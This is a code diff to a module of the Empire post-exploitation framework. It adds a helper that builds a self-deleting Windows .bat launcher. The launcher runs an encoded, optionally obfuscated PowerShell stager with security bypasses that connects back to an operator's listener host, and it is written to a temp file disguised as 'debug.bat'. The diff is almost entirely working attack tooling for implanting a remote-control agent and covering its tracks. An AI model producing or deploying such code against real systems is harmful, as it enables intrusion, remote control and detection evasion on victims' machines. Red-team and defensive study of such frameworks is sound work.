@@ -1,6 +1,49 @@
-from empire.server.core.exceptions import ModuleValidationException
+from empire.server.core.db.base import SessionLocal
+from empire.server.core.exceptions import (
+    ModuleValidationException,
+    StagerGenerationException,
+)
 from empire.server.core.module_context import ModuleContext
 from empire.server.core.module_models import ModuleResult
+
+MAX_BAT_LAUNCHER_CHARS = 8192
+
+
+def _bat_launcher(  # noqa: PLR0913
+    main_menu,
+    listener_name,
+    *,
+    delete=True,
+    obfuscate=False,
+    obfuscation_command=r"Token\All\1",
+    bypasses="",
+):
+    """Build a .bat launcher: ``start /B <one-liner>``, self-deleting if ``delete``."""
+    with SessionLocal() as db:
+        listener = main_menu.listenersv2.get_by_name(db, listener_name)
+        host = listener.options["Host"]["Value"]
+
+    if not host:
+        raise StagerGenerationException("Error in launcher command generation.")
+
+    launcher = main_menu.stagergenv2.generate_launcher(
+        listener_name=listener_name,
+        language="powershell",
+        encode=True,
+        obfuscate=obfuscate,
+        obfuscation_command=obfuscation_command,
+        bypasses=bypasses,
+    )
+
+    if len(launcher) > MAX_BAT_LAUNCHER_CHARS:
+        raise StagerGenerationException(
+            "Launcher code is greater than 8192 characters."
+        )
+
+    code = f"@echo off\nstart /B {launcher}"
+    if delete:
+        code += '\ntimeout /t 1 > nul\ndel "%~f0"'
+    return code
 
 
 class Module:
@@ -13,16 +56,14 @@ class Module:
         # script = helpers.generate_dynamic_powershell_script(moduleCode, "Write-ServiceEXECMD")
 
         # generate the .bat launcher code to write out to the specified location
-        launcher = context.main_menu.stagertemplatesv2.new_instance(
-            "windows_launcher_bat"
+        launcher_code = _bat_launcher(
+            context.main_menu,
+            params["Listener"],
+            delete=params["Delete"],
+            obfuscate=params["Obfuscate"],
+            obfuscation_command=params["ObfuscateCommand"],
+            bypasses=params["Bypasses"],
         )
-        launcher.options["Listener"]["Value"] = params["Listener"]
-        launcher.options["ObfuscateCommand"]["Value"] = params["ObfuscateCommand"]
-        launcher.options["Obfuscate"]["Value"] = params["Obfuscate"]
-        launcher.options["Bypasses"]["Value"] = params["Bypasses"]
-        launcher.options["Delete"]["Value"] = params["Delete"]
-
-        launcher_code = launcher.generate()
 
         # PowerShell code to write the launcher.bat out
         script_end = ';$tempLoc = "$env:temp\\debug.bat"'
